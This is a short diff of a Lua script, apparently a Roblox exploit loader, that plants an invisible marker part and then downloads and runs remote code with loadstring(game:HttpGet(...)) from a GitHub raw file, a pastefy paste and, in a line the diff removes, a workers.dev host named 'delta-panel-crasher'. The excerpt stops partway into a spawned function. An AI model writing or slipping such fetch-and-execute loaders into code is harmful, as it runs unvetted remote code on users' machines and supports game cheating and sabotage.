@@ -1,6 +1,5 @@
 local w=workspace;if w:FindFirstChild("ZLChat") then print("🐦‍🔥🐦‍🔥");return end;local p=Instance.new("Part",w);p.Name="ZLChat";p.Transparency=1;p.Anchored=true;p.CanCollide=false;p.CanTouch=false;p.CanQuery=false
 loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
-loadstring(game:HttpGet("https://delta-panel-crasher.delta-panel-crasher.workers.dev/u/cdddd/loader.lua"))()
 loadstring(game:HttpGet("https://pastefy.app/zxxYVXrO/raw"))()
 task.spawn(function()
     pcall(function()
